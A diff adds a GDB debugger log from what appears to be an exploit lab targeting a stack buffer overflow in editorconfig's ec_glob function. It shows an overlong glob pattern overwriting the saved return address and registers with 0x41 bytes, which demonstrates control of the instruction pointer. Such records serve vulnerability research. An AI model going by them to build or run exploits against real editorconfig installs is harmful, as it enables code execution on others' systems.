@@ -1,0 +1,23 @@
+Breakpoint 1 at 0x17a4: file /home/mesh-home/mishe-tauftauf2shell/lab/frontier/editorconfigglob2shell/work/src-vuln/src/lib/ec_glob.c, line 101.
+[Thread debugging using libthread_db enabled]
+Using host libthread_db library "/lib/x86_64-linux-gnu/libthread_db.so.1".
+
+Breakpoint 1, ec_glob (pattern=<optimized out>, string=0x55555555b2e0 "/home/mesh-home/mishe-tauftauf2shell/lab/frontier/editorconfigglob2shell/work/case-attack/", '*' <repeats 110 times>...) at /home/mesh-home/mishe-tauftauf2shell/lab/frontier/editorconfigglob2shell/work/src-vuln/src/lib/ec_glob.c:108
+108	        for (c = l_pattern; *c; ++ c)
+$1 = (char (*)[8194]) 0x7fffffff8af0
+Stack level 0, frame at 0x7fffffffab40:
+ rip = 0x5555555557a4 in ec_glob (/home/mesh-home/mishe-tauftauf2shell/lab/frontier/editorconfigglob2shell/work/src-vuln/src/lib/ec_glob.c:108); saved rip = 0x4141414141414141
+ called by frame at 0x7fffffffab48
+ source language c.
+ Arglist at 0x7fffffff6a68, args: pattern=<optimized out>, string=0x55555555b2e0 "/home/mesh-home/mishe-tauftauf2shell/lab/frontier/editorconfigglob2shell/work/case-attack/", '*' <repeats 110 times>...
+ Locals at 0x7fffffff6a68, Previous frame's sp is 0x7fffffffab40
+ Saved registers:
+  rbx at 0x7fffffffab08, rbp at 0x7fffffffab10, r12 at 0x7fffffffab18, r13 at 0x7fffffffab20, r14 at 0x7fffffffab28, r15 at 0x7fffffffab30, rip at 0x7fffffffab38
+0x7fffffffab08:	0x4141414141414141	0x4141414141414141
+0x7fffffffab18:	0x4141414141414141	0x4141414141414141
+0x7fffffffab28:	0x4141414141414141	0x4141414141414141
+0x7fffffffab38:	0x4141414141414141	0x4141414141414141
+#0  ec_glob (pattern=<optimized out>, string=0x55555555b2e0 "/home/mesh-home/mishe-tauftauf2shell/lab/frontier/editorconfigglob2shell/work/case-attack/", '*' <repeats 110 times>...) at /home/mesh-home/mishe-tauftauf2shell/lab/frontier/editorconfigglob2shell/work/src-vuln/src/lib/ec_glob.c:108
+#1  0x4141414141414141 in ?? ()
+#2  0x4141414141414141 in ?? ()
+#3  0x4141414141414141 in ?? ()
